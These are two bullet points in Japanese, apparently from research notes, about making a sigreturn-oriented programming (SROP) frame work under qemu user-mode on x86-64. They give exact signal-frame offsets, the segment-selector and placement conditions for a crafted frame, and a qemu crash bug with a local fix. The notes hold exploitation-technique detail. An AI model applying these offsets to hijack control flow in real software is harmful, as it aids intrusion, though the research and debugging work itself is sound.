 - **SROP は qemu 越しでも通る（実測、ただし条件つき）。** `sigframe_dump_x64.c` で実フレームをダンプすると、レイアウトはカーネルと同じだった（`pretcode` の直後が `ucontext`、`mcontext` は uc+40、`RIP` はフレーム+176、`RSP` は +168、`fpstate` ポインタは +232）。自作フレームで `exit(42)` まで通した（[D.6](#d6-x64-の-srop-段階qemu-越しに通した)）。条件は2つで、**フレームの `cs`/`ss` に `0x33`/`0x2b` を入れる**ことと、**フレームを `rsp-8` の位置に置く**こと。どちらも外すと qemu 本体が `assertion failed: (cpu == current_cpu)` で落ちる（qemu 10.2.1 のバグ。`linux-user/i386/signal.c` の `restore_sigcontext` がセグメントセレクタを検証せず `#GP` → `longjmp` するため。手元では「不正セレクタは badframe = SIGSEGV」に直すパッチを当てて確認した）
 - **core ダンプ。** qemu は `qemu_*.core` を吐く（誤ってコミットしたので `.gitignore` に `*.core` を足した）。ネイティブの core 解析手順とは別物として扱う
